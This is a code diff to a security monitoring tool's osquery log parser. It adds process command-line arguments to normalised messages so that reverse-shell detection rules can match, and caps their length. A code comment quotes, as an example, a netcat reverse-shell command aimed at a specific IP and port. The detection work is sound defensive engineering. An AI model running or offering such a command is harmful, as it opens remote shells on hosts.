@@ -57451,13 +57451,29 @@ function parseOsqueryJson(obj: any): NormalizedLog | null {
   const cols = obj.columns || {};
   const user = cols.username || cols.user || cols.uid;
   const pid = cols.pid;
+  // `path || cmdline` meant the command line was reported ONLY when the
+  // executable path was absent — and process_events almost always carries the
+  // path, so in practice cmdline was never seen. The arguments are where the
+  // behaviour lives: `path=/usr/bin/nc` is a utility present on most hosts,
+  // while `nc -e /bin/bash 185.220.101.7 4444` is a reverse shell. Three shipped
+  // detections key on the arguments and could not fire on any osquery
+  // process_event at all — "Reverse Shell Detection", "Reverse Shell Detected on
+  // Linux", "Reverse Shell via Netcat".
+  //
+  // Both are emitted now, and cmd= is omitted when it adds nothing over path=,
+  // so a bare execution does not gain a duplicate field. Appended after the
+  // existing tokens so anything already matching this message keeps matching.
   const path = cols.path || cols.cmdline;
+  const rawCmd = typeof cols.cmdline === "string" ? cols.cmdline : "";
+  // Capped: a command line is attacker-controlled and unbounded, and this string
+  // is fed to ~1750 rule regexes on the hot path.
+  const cmd = rawCmd && rawCmd !== path ? ` cmd=${rawCmd.slice(0, 300)}` : "";
   return {
     timestamp: obj.unixTime ? new Date(parseInt(obj.unixTime) * 1000) : new Date(),
     source: "osquery",
     level: obj.action === "removed" ? "info" : "warn",
     category: "endpoint",
-    message: `[${obj.name}] ${obj.action} on ${obj.hostIdentifier} user=${user || ""} pid=${pid || ""} ${path ? `path=${path}` : ""}`,
+    message: `[${obj.name}] ${obj.action} on ${obj.hostIdentifier} user=${user || ""} pid=${pid || ""} ${path ? `path=${path}` : ""}${cmd}`,
     user: safeUser(user),
     hostname: obj.hostIdentifier,
     // socket_events rows carry a more specific verb (connect/bind) in
